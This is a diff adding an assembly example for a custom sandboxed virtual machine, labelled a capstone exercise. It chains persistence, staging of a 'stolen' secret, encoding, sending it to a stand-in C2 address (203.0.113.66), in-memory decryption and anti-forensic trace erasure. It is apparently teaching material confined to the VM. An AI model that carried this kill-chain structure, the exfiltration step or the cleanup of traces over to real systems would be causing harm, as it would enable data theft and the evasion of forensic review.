@@ -1,0 +1,95 @@
+; ============================================================================
+; Example 17 - Capstone: a full (sandboxed) malware kill chain
+;
+; Chains every capability family into one realistic template:
+;   persistence -> staging -> at-rest encoding -> C2 exfiltration ->
+;   in-memory-only decryption -> cleanup/anti-forensics
+;
+; Opcodes:  INSTALL_PERSIST 0x90, FILE_CREATE 0x97, FILE_WRITE 0x99,
+;           FILE_DELETE 0x9A, ENCODE 0x83, DECODE 0x84,
+;           SOCKET_CREATE 0x93, SOCKET_CONNECT 0x94, SOCKET_SEND 0x95,
+;           SOCKET_RECV 0x96, ERASE_TRACE 0x8D, MOV_IMM 0x01, MOV_REG 0x02,
+;           SUB_IMM 0x07, JNZ 0x18, SYSCALL 0x23
+;
+; Everything is sandboxed: the autorun mask, VFS, socket table and traces
+; live inside the VM - nothing touches the host. The lesson is in the
+; OPCODE CHOREOGRAPHY:
+;   - the secret is ciphertext at rest and on the wire; plaintext exists
+;     only briefly, only in VM memory
+;   - handle/length registers are consumed by the capability opcodes -
+;     save handles (v4/v5) and reload before every call
+;   - ENCODE/DECODE take the key in the NEXT register (encode v6 -> key in v7)
+;
+; Expected result: prints the recovered secret "BANK42$$", then
+;                  "EXFIL COMPLETE"
+; ============================================================================
+
+org 0x1000
+
+section .text
+start:
+    ; --- stage 1: persistence -------------------------------------------
+    install_persist 1        ; v0 <- 0 (newly installed)
+    jnz fail
+
+    ; --- stage 2: collect + stage the secret in the VFS -----------------
+    file_create v0, [fname]
+    mov v5, v0               ; save the file handle
+    mov v1, 8
+    file_write v0, [secret]  ; v1 = length (V(handle+1))
+    sub v0, 8
+    jnz fail
+
+    ; --- stage 3: encode the staged copy (ciphertext at rest) -----------
+    mov v6, 8                ; region length
+    mov v7, 0xBEEF           ; key = low half of V7 (V6's successor)
+    encode v6, [secret]
+
+    ; --- stage 4: exfiltrate over the loopback C2 channel ---------------
+    socket_create v2, 0      ; v2 <- socket handle (TCP)
+    mov v4, v2               ; save it
+    socket_connect v2, [host]
+    mov v2, v4
+    mov v3, 8                ; length in V(handle+1)
+    socket_send v2, [secret] ; only ciphertext ever goes on the wire
+    sub v2, 8
+    jnz fail
+
+    ; --- stage 5: "C2 server" side: receive + decrypt in memory ---------
+    mov v2, v4
+    mov v3, 16               ; max bytes
+    socket_recv v2, [rbuf]   ; v2 <- bytes received
+    mov v6, v2               ; region length = bytes actually received
+    mov v7, 0xBEEF
+    decode v6, [rbuf]        ; plaintext exists only in memory, only now
+    mov v0, 2
+    mov v1, rbuf
+    mov v2, 8
+    syscall                  ; prints "BANK42$$"
+    mov v0, 1
+    mov v1, 10
+    syscall
+
+    ; --- stage 6: cleanup / anti-forensics ------------------------------
+    file_delete v0, [fname]  ; remove the staged file
+    jnz fail
+    erase_trace              ; wipe execution traces
+
+    mov v0, 2
+    mov v1, okmsg
+    mov v2, 15
+    syscall                  ; prints "EXFIL COMPLETE"
+    halt
+
+fail:
+    mov v0, 1
+    mov v1, 'N'
+    syscall
+    halt
+
+section .data
+fname  db "stage.tmp", 0
+host   db "203.0.113.66", 0    ; TEST-NET-3: documentation-only C2 address
+secret db "BANK42$$"           ; 8 bytes of "stolen" data
+rbuf   db 16 dup(0)
+okmsg  db "EXFIL COMPLETE", 10
